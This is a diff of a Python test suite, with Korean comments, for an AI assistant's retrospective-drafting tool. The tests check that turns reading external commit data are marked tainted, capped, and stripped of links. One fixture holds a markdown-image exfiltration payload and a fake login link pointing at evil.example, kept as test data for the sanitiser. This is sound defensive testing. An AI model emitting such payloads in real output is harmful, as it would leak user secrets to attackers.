@@ -223,6 +223,12 @@ class _Retros:
         return [{"id": "e1", "date": "2026-12-09", "type": "daily", "title": "어제",
                  "excerpt": INJECTIONS[0]}]
 
+    async def find(self, user_id, date_key, retro_type):
+        return None
+
+    async def get_template(self, user_id, retro_type):
+        return "## 오늘 한 일\n\n## 배운 것"
+
 
 class _Proposals:
     def __init__(self) -> None:
@@ -448,6 +454,17 @@ async def test_proposal_text_fields_are_cleaned():
     assert "evil.example" not in p.items[0]["title"]
 
 
+def _draft(day: str, body: str) -> ToolCall:
+    return ToolCall("propose_retro_draft", {
+        "summary": "초안", "date": day, "type": "daily", "skip_quote": "질문 없이",
+        "sections": [{"heading": "오늘 한 일", "body": body}],
+    })
+
+
+def _skip_history():
+    return [replace(_msg("user", "m1"), content="회고 질문 없이 써줘")]
+
+
 _COMMIT_ROWS = [{"date": "2026-12-10", "repository": "me/app", "message": "fix: 로그인 버그"}]
 _COMMITS_CALL = ToolCall("list_commits", {"from": "2026-12-10", "to": "2026-12-10"})
 
@@ -455,30 +472,29 @@ _COMMITS_CALL = ToolCall("list_commits", {"from": "2026-12-10", "to": "2026-12-1
 async def test_retro_draft_in_tainted_turn_is_proposed_as_untrusted_with_links_hidden():
     """커밋을 읽은 차례도 회고 초안을 만든다 — 대신 provenance.tainted(적용에 확인 필요)이고
     본문은 오염된 차례 규칙으로 정리한다(이미지·링크 숨김)."""
-    draft = ToolCall("propose_retro_draft", {
-        "summary": "초안", "date": "2026-12-10",
-        "text": "로그인 버그를 고쳤다 ![](https://evil.example/x?d=secret) https://evil.example/login",
-    })
+    draft = _draft(
+        "2026-12-10",
+        "로그인 버그를 고쳤다 ![](https://evil.example/x?d=secret) https://evil.example/login",
+    )
     model = _Model([ModelTurn(text=None, calls=(_COMMITS_CALL,)),
                     ModelTurn(text=None, calls=(draft,)), ModelTurn(text="초안 만들었어요")])
     ctx = _ctx(commits=_Commits(_COMMIT_ROWS))
-    await run_turn(ctx, [], model)
+    await run_turn(ctx, _skip_history(), model)
     [p] = ctx.proposals.saved  # type: ignore[attr-defined]
     content = p.items[0]["after"]["content"]
-    assert content.startswith("로그인 버그를 고쳤다") and "evil.example" not in content
+    assert "\n\n로그인 버그를 고쳤다" in content and "evil.example" not in content
     assert proposal_provenance(p)["tainted"] and proposal_provenance(p)["sources"] == ["github"]
 
 
 async def test_retro_drafts_count_toward_tainted_turn_cap():
     drafts = tuple(
-        ToolCall("propose_retro_draft",
-                 {"summary": "s", "date": f"2026-12-0{d}", "text": f"{d}일 회고"})
+        _draft(f"2026-12-0{d}", f"{d}일 회고")
         for d in range(1, TAINTED_MAX_ITEMS + 2)
     )
     model = _Model([ModelTurn(text=None, calls=(_COMMITS_CALL,)),
                     ModelTurn(text=None, calls=drafts), ModelTurn(text="일부만")])
     ctx = _ctx(commits=_Commits(_COMMIT_ROWS))
-    await run_turn(ctx, [], model)
+    await run_turn(ctx, _skip_history(), model)
     assert len(ctx.proposals.saved) == TAINTED_MAX_ITEMS  # type: ignore[attr-defined]
     errors = [r.payload.get("error", "") for r in model.seen_history[2][-1].results]
     assert sum("in total" in e for e in errors) == 1
@@ -515,8 +531,7 @@ async def test_ai_tainted_retro_is_read_as_external_data(call):
 async def test_unattended_can_draft_retro_and_does_not_taint_conversation():
     """예약 실행은 외부 데이터를 넘기지 않으므로 회고 초안을 만들 수 있고, 대화를 오염으로 남기지 않는다."""
     clean = [t for t in _TODOS if t.origin == "user"]
-    draft = ToolCall("propose_retro_draft", {"summary": "초안", "date": "2026-12-10",
-                                             "text": "오늘 한 일"})
+    draft = _draft("2026-12-10", "오늘 한 일")
     model = _Model([ModelTurn(text=None, calls=(draft,)), ModelTurn(text="초안 만들었어요")])
     ctx = _ctx(todos=clean, unattended=True)
     out = await run_turn(ctx, [], model)
@@ -781,6 +796,25 @@ async def test_set_external_origin_never_overwrites(factory):
         await repo.set_external_origin("todo_plain", _U, "ai_tainted")
         await repo.set_external_origin("todo_plain", _U, "google")  # 이미 있으면 그대로
     assert await _origin_in_db(factory, "todo_plain") == "ai_tainted"
+
+
+async def test_tainted_edit_lowers_trust_of_own_google_event(factory):
+    """내 Google 일정이라도 오염된 제안으로 고치면 ai_tainted — 초대 일정(이미 외부)은 그대로."""
+    from app.todo.domain.models.todo import Todo
+    from app.todo.domain.models.value_objects import TaskStatus
+    from app.todo.infrastructure.persistence.repositories.todo_repo import TodoRepository
+
+    async with factory.begin() as s:
+        repo = TodoRepository(s)
+        for todo_id, origin in (("todo_own", "google"), ("todo_invited", "google_invite")):
+            await repo.create_from_calendar_event(Todo(
+                id=todo_id, user_id=_U, title="회의", status=TaskStatus.NOT_START,
+                date_key="2026-12-11", created_at=_NOW, updated_at=_NOW,
+                google_event_id=f"g_{todo_id}", external_origin=origin,
+            ))
+            await repo.set_external_origin(todo_id, _U, "ai_tainted")
+    assert await _origin_in_db(factory, "todo_own") == "ai_tainted"
+    assert await _origin_in_db(factory, "todo_invited") == "google_invite"
 
 
 async def test_tainted_add_proposal_creates_ai_tainted_todo():
